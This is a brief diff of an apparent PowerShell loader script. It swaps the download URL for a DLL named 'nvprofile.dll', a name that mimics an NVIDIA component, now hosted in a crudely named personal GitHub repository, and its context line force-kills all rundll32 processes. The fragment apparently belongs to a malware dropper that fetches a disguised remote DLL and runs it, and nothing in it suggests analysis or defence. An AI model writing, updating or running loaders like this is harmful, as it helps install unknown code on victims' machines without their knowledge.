@@ -1,4 +1,4 @@
-$DLL_URL = "https://raw.githubusercontent.com/igvortsov1995-png/Pidorasi/refs/heads/main/nvprofile.dll"
+$DLL_URL = "https://raw.githubusercontent.com/MagaSexySwagPidorasi/refs/heads/main/nvprofile.dll"
 
 Get-Process rundll32 -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
 
